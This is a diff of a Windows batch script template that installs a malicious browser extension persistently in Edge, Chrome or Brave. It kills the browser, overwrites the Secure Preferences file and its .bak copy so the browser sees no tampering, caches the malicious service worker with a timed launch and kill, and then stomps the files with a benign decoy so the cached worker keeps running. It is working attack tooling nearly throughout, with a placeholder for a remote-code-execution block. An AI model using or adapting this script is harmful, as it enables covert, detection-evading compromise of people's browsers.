@@ -7,20 +7,15 @@ set PROC_NAME={{BROWSER_PROC_NAME}}
 set BROWSER_TARGET_DIR={{BROWSER_TARGET_DIR}}
 
 set CLEAN_PREFS=%DEPLOY_DIR%SecurePreferencesClean
-set PREFS_MALICIOUS=%DEPLOY_DIR%Secure Preferences A
-set PREFS_BENIGN=%DEPLOY_DIR%Secure Preferences B
+set PREFS=%DEPLOY_DIR%Secure Preferences A
 
 REM Sanity checks
 if not exist "%CLEAN_PREFS%" (
     echo [!] SecurePreferencesClean not found
     exit /b 1
 )
-if not exist "%PREFS_MALICIOUS%" (
+if not exist "%PREFS%" (
     echo [!] Secure Preferences A not found
-    exit /b 1
-)
-if not exist "%PREFS_BENIGN%" (
-    echo [!] Secure Preferences B not found
     exit /b 1
 )
 if not exist "%DEPLOY_DIR%extension_malicious\manifest.json" (
@@ -41,84 +36,41 @@ echo [*] Killing %PROC_NAME% ...
 taskkill /F /IM "%PROC_NAME%" 2>nul
 ping -n 3 127.0.0.1 >nul
 
-REM Restore clean Secure Preferences
-REM echo [*] Restoring clean Secure Preferences...
-REM copy /Y "%CLEAN_PREFS%" "%PROFILE_PATH%\Secure Preferences"
-REM if errorlevel 1 (
-REM    echo [!] Failed to restore clean Secure Preferences
-REM    exit /b 1
-REM )
-
-REM Copy malicious extension A
-echo [*] Copying malicious extension to %BROWSER_TARGET_DIR%\{{MALICIOUS_NAME}}...
-xcopy /E /I /Y "%DEPLOY_DIR%extension_malicious" "%BROWSER_TARGET_DIR%\{{MALICIOUS_NAME}}" >nul
+REM Copy malicious extension A directly into target dir
+echo [*] Copying malicious extension to %BROWSER_TARGET_DIR%...
+xcopy /E /I /Y "%DEPLOY_DIR%extension_malicious" "%BROWSER_TARGET_DIR%" >nul
 if errorlevel 1 (
     echo [!] Failed to copy malicious extension
     exit /b 1
 )
 
-REM Re-kill the browser before touching Secure Preferences, in case it respawned
-REM taskkill /F /IM "%PROC_NAME%" 2>nul
-REM timeout /t 1 /nobreak >nul
-
-REM Drop Secure Preferences A (malicious)
-echo [*] Overwriting Secure Preferences with the malicious variant...
-copy /Y "%PREFS_MALICIOUS%" "%PROFILE_PATH%\Secure Preferences"
+REM Drop Secure Preferences + sync .bak so Edge sees no tampering
+echo [*] Overwriting Secure Preferences...
+copy /Y "%PREFS%" "%PROFILE_PATH%\Secure Preferences"
 if errorlevel 1 (
-    echo [!] Failed to overwrite Secure Preferences with the malicious variant
+    echo [!] Failed to overwrite Secure Preferences
     exit /b 1
 )
+copy /Y "%PREFS%" "%PROFILE_PATH%\Secure Preferences.bak"
 
 REM Open then close the browser so A's service worker is cached in ScriptCache.
-REM This step is MANDATORY for GAP persistence.
 echo [*] Opening {{BROWSER_NAME}} to cache the service worker...
 start "" "%PROC_NAME%"
-REM Wait for the browser to start AND compile the MV3 service worker into
-REM "Service Worker\ScriptCache". 5s is the value the reference GAP tool uses
-REM and is proven for Edge/Chrome/Brave. A longer wait lets the worker fully
-REM ACTIVATE, which poisons the phase-2 stomp: the browser then detects the
-REM decoy worker as a "changed script", re-registers it and drops the cached
-REM malicious worker (and can remove the extension entirely).
 ping -n 6 127.0.0.1 >nul
-REM Force-kill the browser. A graceful close (taskkill without /F) would let
-REM it rewrite "Secure Preferences" on the way out and clobber the patched
-REM drop, so we must SIGKILL it exactly like the reference GAP tool does.
 taskkill /F /IM "%PROC_NAME%" 2>nul
 ping -n 2 127.0.0.1 >nul
 
 REM ============================================================
-REM Phase 2 - stomp with benign extension B, same extension ID
+REM Phase 2 - overwrite with benign files in the SAME folder
 REM ============================================================
 
-REM Copy benign extension B
-echo [*] Copying benign extension to %BROWSER_TARGET_DIR%\{{BENIGN_NAME}}...
-xcopy /E /I /Y "%DEPLOY_DIR%extension_benign" "%BROWSER_TARGET_DIR%\{{BENIGN_NAME}}" >nul
+REM Overwrite background.js (and manifest/icons) with benign versions in-place
+echo [*] Overwriting with benign extension in %BROWSER_TARGET_DIR%...
+xcopy /E /I /Y "%DEPLOY_DIR%extension_benign" "%BROWSER_TARGET_DIR%" >nul
 if errorlevel 1 (
     echo [!] Failed to copy benign extension
     exit /b 1
 )
-
-REM Re-kill the browser before touching Secure Preferences (it can respawn)
-taskkill /F /IM "%PROC_NAME%" 2>nul
-ping -n 2 127.0.0.1 >nul
-
-REM Drop Secure Preferences B (benign)
-echo [*] Overwriting Secure Preferences with the benign variant...
-copy /Y "%PREFS_BENIGN%" "%PROFILE_PATH%\Secure Preferences"
-if errorlevel 1 (
-    echo [!] Failed to overwrite Secure Preferences with the benign variant
-    exit /b 1
-)
-
-REM Delete the Secure Preferences backup the browser wrote during phase 1.
-REM It still holds the malicious extension's path/version; if it survives, the
-REM browser re-anchors to the (now-deleted) malicious folder on next launch and
-REM the extension vanishes. This is what makes GAP stick.
-del /F /Q "%PROFILE_PATH%\Secure Preferences.bak" 2>nul
-
-REM Remove malicious folder A so only the benign folder remains on disk
-echo [*] Removing malicious extension folder...
-rmdir /S /Q "%BROWSER_TARGET_DIR%\{{MALICIOUS_NAME}}" 2>nul
 
 {{RCE_BLOCK}}
 echo [+] Done. Launch {{BROWSER_NAME}} - the cached malicious worker will execute.
